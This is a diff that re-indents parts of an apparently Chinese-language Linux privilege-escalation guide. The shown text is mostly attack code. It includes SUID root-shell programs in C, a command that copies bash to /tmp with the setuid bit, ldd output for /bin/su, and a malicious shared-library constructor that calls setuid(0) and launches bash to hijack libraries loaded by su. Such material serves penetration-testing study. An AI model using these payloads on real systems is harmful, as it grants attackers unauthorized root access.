@@ -15,9 +15,9 @@ cp /bin/bash /tmp/b && chmod +s /tmp/b
 ```c
 //gcc payload.c -o payload
 int main(void){
-setresuid(0, 0, 0); //Set as user suid user
-system("/bin/sh");
-return 0;
+    setresuid(0, 0, 0); //Set as user suid user
+    system("/bin/sh");
+    return 0;
 }
 ```
 
@@ -28,9 +28,9 @@ return 0;
 #include <sys/types.h>
 
 int main(){
-setuid(getuid());
-system("/bin/bash");
-return 0;
+    setuid(getuid());
+    system("/bin/bash");
+    return 0;
 }
 ```
 
@@ -41,11 +41,11 @@ return 0;
 #include <unistd.h>
 
 int main(void) {
-char *const paramList[10] = {"/bin/bash", "-p", NULL};
-const int id = 1000;
-setresuid(id, id, id);
-execve(paramList[0], paramList, NULL);
-return 0;
+    char *const paramList[10] = {"/bin/bash", "-p", NULL};
+    const int id = 1000;
+    setresuid(id, id, id);
+    execve(paramList[0], paramList, NULL);
+    return 0;
 }
 ```
 ## 覆盖文件以提升权限
@@ -64,14 +64,14 @@ return 0;
 检查 binary 使用的 shared libraries；在此示例中，使用 `ldd` 检查 `/bin/su`。<sup>[[9]](#references)</sup>
 ```bash
 ldd /bin/su
-linux-vdso.so.1 (0x00007ffef06e9000)
-libpam.so.0 => /lib/x86_64-linux-gnu/libpam.so.0 (0x00007fe473676000)
-libpam_misc.so.0 => /lib/x86_64-linux-gnu/libpam_misc.so.0 (0x00007fe473472000)
-libaudit.so.1 => /lib/x86_64-linux-gnu/libaudit.so.1 (0x00007fe473249000)
-libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007fe472e58000)
-libdl.so.2 => /lib/x86_64-linux-gnu/libdl.so.2 (0x00007fe472c54000)
-libcap-ng.so.0 => /lib/x86_64-linux-gnu/libcap-ng.so.0 (0x00007fe472a4f000)
-/lib64/ld-linux-x86-64.so.2 (0x00007fe473a93000)
+        linux-vdso.so.1 (0x00007ffef06e9000)
+        libpam.so.0 => /lib/x86_64-linux-gnu/libpam.so.0 (0x00007fe473676000)
+        libpam_misc.so.0 => /lib/x86_64-linux-gnu/libpam_misc.so.0 (0x00007fe473472000)
+        libaudit.so.1 => /lib/x86_64-linux-gnu/libaudit.so.1 (0x00007fe473249000)
+        libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007fe472e58000)
+        libdl.so.2 => /lib/x86_64-linux-gnu/libdl.so.2 (0x00007fe472c54000)
+        libcap-ng.so.0 => /lib/x86_64-linux-gnu/libcap-ng.so.0 (0x00007fe472a4f000)
+        /lib64/ld-linux-x86-64.so.2 (0x00007fe473a93000)
 ```
 `ldd` 报告 shared-object 依赖关系，而 dynamic linker 使用 ELF metadata 及其搜索规则在运行时加载它们。<sup>[[9]](#references)[[10]](#references)</sup>
 
@@ -102,9 +102,9 @@ void inject()__attribute__((constructor));
 
 void inject()
 {
-setuid(0);
-setgid(0);
-system("/bin/bash");
+    setuid(0);
+    setgid(0);
+    system("/bin/bash");
 }
 ```
 如果替换内容被具有特权的 **`/bin/su`** 进程成功加载，该 constructor 可以使用该进程的权限启动 **`/bin/bash`**；确切结果取决于环境。<sup>[[10]](#references)[[15]](#references)</sup>
